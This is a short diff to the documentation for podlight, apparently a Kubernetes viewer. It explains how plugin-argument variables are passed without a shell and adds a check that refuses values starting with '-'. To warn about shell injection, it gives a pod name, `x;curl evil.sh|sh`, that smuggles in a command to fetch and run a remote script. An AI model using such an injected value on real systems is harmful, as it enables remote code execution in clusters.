@@ -650,7 +650,7 @@ In plugin arguments, podlight replaces these variables:
 - `$NAME`, `$NAMESPACE`, `$CONTEXT`, `$KIND`, `$RESOURCE`, `$POD` and `$CONTAINER`.
 - Every column of the row, named in upper case with `_` for spaces (`$IMAGE`, `$NODE`, `$STATUS`).
 
-The command runs directly, not through a shell, and each variable becomes part of one argument, so a value cannot add arguments or commands. That stops if the plugin runs a shell itself: names, labels and images come from whoever can create objects in the cluster, and a pod named `x;curl evil.sh|sh` would run inside `sh -c "kubectl logs $NAME"`. When a plugin needs a shell, pass the values as the shell's own arguments and quote them there:
+The command runs directly, not through a shell, and each variable becomes part of one argument, so a value cannot add arguments or commands; a value that would start an argument with `-` (and so be read as a flag, such as kubectl's `--server`) is refused. That stops if the plugin runs a shell itself: names, labels and images come from whoever can create objects in the cluster, and a pod named `x;curl evil.sh|sh` would run inside `sh -c "kubectl logs $NAME"`. When a plugin needs a shell, pass the values as the shell's own arguments and quote them there:
 
 ```yaml
     command: sh
